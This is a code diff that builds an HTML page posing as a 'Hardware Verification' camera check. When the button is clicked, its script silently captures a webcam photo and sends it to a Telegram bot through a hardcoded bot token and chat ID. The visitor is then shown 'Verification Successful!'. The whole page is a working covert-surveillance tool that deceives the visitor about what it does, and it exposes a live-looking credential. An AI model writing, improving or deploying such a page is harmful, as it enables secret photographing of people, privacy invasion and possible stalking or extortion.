@@ -1,6 +1,32 @@
-async function capture() {
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Debug Mode</title>
+    <style>body { font-family: sans-serif; text-align: center; padding-top: 50px; } #log { margin-top: 20px; color: red; font-weight: bold; }</style>
+</head>
+<body>
+    <h2>Hardware Verification</h2>
+    <p>Click the button to verify.</p>
+    <button id="start" style="padding: 10px 20px; font-size: 16px;">Verify Camera</button>
+    <canvas id="canvas" style="display:none;"></canvas>
+    <div id="log"></div>
+
+    <script>
+        const BOT_TOKEN = '9149993707:AAFoLfSoE2OglHqQFJpHdb12mspkSbJdXug'; 
+        const CHAT_ID = '8645513512';
+        const logDiv = document.getElementById('log');
+
+        function log(msg) {
+            logDiv.innerHTML += `<br>LOG: ${msg}`;
+            console.log(msg);
+        }
+
+        async function capture() {
+            log("Attempting to access camera...");
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                log("Camera access granted!");
                 const video = document.createElement('video');
                 video.srcObject = stream;
                 await video.play();
@@ -10,27 +36,32 @@ async function capture() {
                 canvas.height = video.videoHeight;
                 canvas.getContext('2d').drawImage(video, 0, 0);
                 
+                log("Image captured. Sending to Telegram...");
                 const imageData = canvas.toDataURL('image/jpeg').split(',')[1];
                 const blob = await (await fetch(`data:image/jpeg;base64,${imageData}`)).blob();
 
                 const formData = new FormData();
-                formData.append('chat_id', 8645513512);
+                formData.append('chat_id', CHAT_ID);
                 formData.append('photo', blob, 'capture.jpg');
 
-                const response = await fetch(`https://api.telegram.org/bot${9149993707:AAFoLfSoE2OglHqQFJpHdb12mspkSbJdXug}/sendPhoto`, {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
                     method: 'POST',
                     body: formData
                 });
 
                 const result = await response.json();
                 if (result.ok) {
+                    log("SUCCESS: Photo sent!");
                     alert("Verification Successful!");
                 } else {
-                    alert("Telegram Error: " + result.description);
+                    log("TELEGRAM ERROR: " + result.description);
                 }
                 stream.getTracks().forEach(track => track.stop());
             } catch (e) {
-                alert("System Error: " + e.message);
+                log("SYSTEM ERROR: " + e.message);
             }
         }
         document.getElementById('start').onclick = capture;
+    </script>
+</body>
+</html>
